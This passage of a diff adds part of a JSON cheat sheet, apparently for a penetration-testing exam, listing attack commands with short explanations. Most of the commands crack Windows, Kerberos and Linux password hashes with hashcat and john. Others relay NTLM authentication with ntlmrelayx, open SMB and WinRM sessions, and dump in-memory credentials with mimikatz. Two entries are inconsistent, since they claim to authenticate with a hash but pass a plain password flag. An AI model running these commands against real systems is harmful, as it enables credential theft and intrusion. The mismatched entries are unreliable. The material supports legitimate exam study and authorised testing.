wordlist that takes minutes against NTLM can take hours against them - that is a reason to look for another route, not a reason to wait. Where a Kerberos ticket was issued with AES rather than RC4 the mode is different, so read the hash prefix instead of assuming the common case.",
+  "alternatives": [
+   {
+    "cmd": "john --format=NT hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "The same NT hash cracked with john rather than hashcat - an equivalent, not an extra step"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password'",
+    "explanation": "Authenticate with a hash over SMB. Only NTLM can be used this way"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u 'user' -p 'password'",
+    "explanation": "Authenticate with a hash to a WinRM shell on 5985"
+   },
+   {
+    "cmd": "hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack cached domain credentials",
+    "note": "Deliberately slow - roughly fifty times slower than NTLM for the same wordlist. If this is your only route, look harder for another one first."
+   },
+   {
+    "cmd": "john --format=mscash2 dcc2.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "The same cached-credential crack with john"
+   },
+   {
+    "cmd": "hashcat -m 5600 captured.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack captured network authentication material"
+   },
+   {
+    "cmd": "john --format=netntlmv2 captured.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "The same capture cracked with john"
+   },
+   {
+    "cmd": "impacket-ntlmrelayx -t $IP -smb2support",
+    "explanation": "Relay the captured authentication instead of cracking it",
+    "note": "Only works where SMB signing is off on the target. Check that before building a relay."
+   },
+   {
+    "cmd": "hashcat -m 13100 kerb.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack a Kerberos service ticket encrypted with RC4 - the common case"
+   },
+   {
+    "cmd": "hashcat -m 19700 kerb-aes.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack a Kerberos service ticket encrypted with AES-256. Read the hash prefix rather than assuming RC4"
+   },
+   {
+    "cmd": "john --format=krb5tgs kerb.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Crack a Kerberos service ticket with john, which handles either encryption type"
+   },
+   {
+    "cmd": "hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack AS-REP material from accounts with pre-authentication disabled"
+   },
+   {
+    "cmd": "john --format=krb5asrep asrep.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "The same AS-REP crack with john"
+   },
+   {
+    "cmd": "hashcat -m 1800 shadow.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack a SHA-512 Linux shadow hash, the usual modern case"
+   },
+   {
+    "cmd": "hashcat -m 500 shadow-md5.hash /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack an older MD5-based Linux shadow hash"
+   },
+   {
+    "cmd": "john --wordlist=/usr/share/wordlists/rockyou.txt shadow.txt",
+    "explanation": "Let john detect the shadow format itself, which is the quicker path when you are unsure"
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
+    "explanation": "Dump in-memory credentials, including plaintext where present. Runs on the Windows target, not on Kali",
+    "note": "Needs an elevated shell on the target. Not part of Kali - confirm you have a copy and a way to transfer it before exam day."
+   }
+  ],
+  "install": "hashid, hashcat, john, impacket, nxc and evil-winrm are available on Kali. mimikatz is not: check whether your install has a copy under /usr/share/windows-resources/ and otherwise obtain one before exam day, because it has to be transferred to the Windows target to run."
+ }
+]
